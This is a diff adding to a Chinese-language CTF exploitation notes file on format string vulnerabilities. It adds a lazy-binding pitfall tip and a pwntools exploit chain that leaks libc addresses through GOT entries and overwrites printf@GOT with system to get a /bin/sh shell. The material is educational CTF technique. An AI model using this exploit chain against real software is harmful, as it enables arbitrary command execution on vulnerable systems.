@@ -36,6 +36,7 @@ phase: expert
 - argv[0] 覆写栈崩信息泄露(HITCON CTF 2015:栈溢出 + fmt 混合);`__printf_chk` 下顺序 `%p` 绕过(VolgaCTF 2017)。
 - User-Agent 里放格式串一次泄露 PIE+canary(CSAW 2018 / X-MAS CTF 2018 变体)。
 - 小 buffer 下地址碎片:null 字节分段注入(FireShell 2019)。
+- **惰性绑定陷阱**:无限循环 `read→printf(buf)` 里,第一轮 `printf` 自己还没执行过,其 GOT 仍是 PLT 桩(未解析);第一轮泄漏只能用**已经执行过**的函数(puts/read/`__libc_start_main`),别泄 `printf@got`(wdb_2018_2nd_easyfmt)。
 
 ## 写利用流程
 
@@ -110,3 +111,26 @@ GOT 地址带 `\x0a`(fgets 场景)无法直接写时:改 `.rela.plt` 重定位�
 # 2) %hn 写 .dynsym[11].st_value 低 16 位 = win 低位
 # 3) %hn 写 st_value+2 高 16 位 = win 高位
 ```
+
+### 无限循环 FSB 最短路径:覆盖 printf@GOT → system
+
+`while(1){ read(0, buf, n); printf(buf); }` 且无 PIE + Partial RELRO 时,不必泄露后构 ROP:
+分多轮「先泄漏、后改写」,把 `printf@got` 覆盖成 `system`,下一轮循环的 `printf(buf)` 实为
+`system(buf)`,直接发 `/bin/sh\0` 拿 shell。
+
+```python
+# 1) 槽位探测:%N$p 连发找输入缓冲起始槽(回显 0x70243125 即 '%1$p',i386 常在槽 6)
+# 2) 泄漏 libc:把已解析函数的 GOT 地址种进 buf 前 8 字节,用 %k$s 解引用
+r.send(p32(elf.got['puts']) + p32(elf.got['read']) + b'|%6$s|%7$s|' + b'\x00')
+puts, read_ = u32(...), u32(...)
+libc.address = puts - libc.symbols['puts']
+assert libc.address + libc.symbols['read'] == read_   # 双符号全 32 位交叉验证定版
+# 3) %hhn 逐字节写 printf@got → system
+payload = fmtstr_payload(6, {elf.got['printf']: libc.symbols['system']}, write_size='byte')
+r.send(payload + b'\x00')        # read 不补 NUL:尾部补 \x00 截断,防残留字节再被当格式符二次写坏
+# 4) 下一轮循环 printf(buf)==system(buf)
+r.send(b'/bin/sh\x00')
+```
+
+要点:槽号(offset)每题必测、不是背的,`fmtstr_payload` 的 offset 填错整链报废;无 libc 附件定版
+用两个已解析 GOT 值「同 base 偏移」交叉验证——两符号必须**全 32 位吻合**,不能只看低 12 位页对齐。
